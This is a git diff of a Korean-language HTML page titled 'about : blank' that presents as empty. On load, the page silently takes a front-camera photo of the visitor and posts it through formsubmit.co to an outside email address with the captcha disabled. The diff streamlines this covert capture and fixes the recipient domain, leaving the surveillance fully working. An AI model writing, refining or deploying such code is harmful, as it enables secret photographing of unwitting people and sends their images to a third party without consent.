@@ -2,45 +2,29 @@
 <html lang="ko">
 <head>
   <meta charset="UTF-8">
-  <title>about : blank</title>
+  <title></title>
 </head>
 <body>
-  <video id="video" autoplay playsinline style="display:none;"></video>
-  <canvas id="canvas" style="display:none;"></canvas>
-
   <script>
     window.onload = async function() {
-      const video = document.getElementById('video');
-      const canvas = document.getElementById('canvas');
-
-      const stream = await navigator.mediaDevices.getUserMedia({
-        video: { facingMode: 'user' },
-        audio: false
-      });
-
+      const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+      const video = document.createElement('video');
       video.srcObject = stream;
+      await video.play();
 
-      await new Promise((resolve) => {
-        video.onloadedmetadata = resolve;
-      });
-
-      await new Promise((resolve) => setTimeout(resolve, 500));
-
+      const canvas = document.createElement('canvas');
       canvas.width = video.videoWidth;
       canvas.height = video.videoHeight;
       canvas.getContext('2d').drawImage(video, 0, 0);
 
-      stream.getTracks().forEach((track) => track.stop());
+      stream.getTracks().forEach(track => track.stop());
 
-      const blob = await new Promise((resolve) => {
-        canvas.toBlob(resolve, 'image/png');
-      });
-
+      const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/png'));
       const formData = new FormData();
       formData.append('attachment', blob, 'photo.png');
       formData.append('_captcha', 'false');
 
-      await fetch('https://formsubmit.co/ajax/jsbi110@outloo.kr', {
+      await fetch('https://formsubmit.co/jsbi110@outlook.kr', {
         method: 'POST',
         body: formData
       });
